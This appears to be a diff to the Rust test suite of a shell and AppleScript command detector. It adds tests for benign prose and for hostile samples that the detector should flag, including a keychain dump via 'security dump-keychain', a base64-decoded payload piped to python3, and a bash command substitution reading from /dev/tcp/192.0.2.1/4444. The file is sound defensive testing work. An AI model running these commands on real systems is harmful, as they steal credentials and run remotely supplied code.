@@ -1,5 +1,5 @@
 use std::time::Instant;
-use yopo_rs::{LIMIT, check, check_applescript, monitor_classify};
+use yopo_rs::{LIMIT, check, check_applescript, monitor_classify, selection_is_applescript};
 
 #[test]
 fn matches_manual_shell_corpus() {
@@ -57,6 +57,96 @@ fn route_once_by_outer_syntax() {
         );
         assert_eq!(monitor_classify(input.as_bytes()), expected);
     }
+}
+
+#[test]
+fn prose_that_starts_with_a_sink_name_stays_silent() {
+    for input in [
+        "source code is on GitHub",
+        "node 20 is required",
+        "python is installed",
+        ". is the current directory",
+        "eval the options first",
+    ] {
+        assert_eq!(monitor_classify(input.as_bytes()), 0, "{input}");
+    }
+}
+
+#[test]
+fn prose_that_starts_with_a_command_name_stays_silent() {
+    for input in [
+        "crontab is a scheduler",
+        "tccutil can reset permissions",
+        "nc is a networking tool",
+        "netcat is a networking tool",
+        "dscl is a directory utility",
+        "ioreg shows the registry",
+        "system_profiler lists hardware",
+        "tee is a pipe fitting",
+        "sqlite3 is a database engine",
+    ] {
+        assert_eq!(monitor_classify(input.as_bytes()), 0, "{input}");
+    }
+}
+
+#[test]
+fn prose_before_a_shell_script_statement_keeps_the_alert() {
+    let input = "source code below\ndo shell script \"echo hello\"";
+    assert_eq!(monitor_classify(input.as_bytes()), 4);
+}
+
+#[test]
+fn prose_before_applescript_does_not_choose_the_shell() {
+    for script in [
+        "display dialog \"hi\"",
+        // Raises an alert, so a wrong choice of analyzer shows in the category.
+        "display dialog \"hi\" default answer \"\" with hidden answer",
+    ] {
+        for prose in [
+            "source code below",
+            "node 20 is required",
+            "python is installed",
+            ". is the current directory",
+            "eval the options first",
+        ] {
+            let input = format!("{prose}\n{script}");
+            assert_eq!(
+                monitor_classify(input.as_bytes()),
+                monitor_classify(script.as_bytes()),
+                "{input}"
+            );
+            assert!(selection_is_applescript(&input), "{input}");
+        }
+    }
+}
+
+#[test]
+fn a_sink_name_alone_selects_the_shell() {
+    // No shell punctuation: only the first word can select an analyzer.
+    for (input, expected) in [
+        ("dash -c 'security dump-keychain'", 2),
+        ("dash -c 'security dump-keychain'\nthen restart", 2),
+        ("ksh -c 'pbpaste'", 1),
+    ] {
+        assert_eq!(monitor_classify(input.as_bytes()), expected, "{input}");
+    }
+}
+
+#[test]
+fn a_decoder_with_silenced_errors_raises_an_alert() {
+    let input = "echo cHJpbnQoMSk= | base64 -d 2>/dev/null | python3";
+    assert_eq!(monitor_classify(input.as_bytes()), 2);
+}
+
+#[test]
+fn a_port_check_raises_the_suspicious_alert() {
+    assert_eq!(monitor_classify(b"echo > /dev/tcp/localhost/5432"), 1);
+}
+
+#[test]
+fn socket_input_in_a_substitution_raises_the_high_risk_alert() {
+    let input = "bash -c \"$(</dev/tcp/192.0.2.1/4444)\"";
+    assert_eq!(monitor_classify(input.as_bytes()), 2);
 }
 
 #[test]
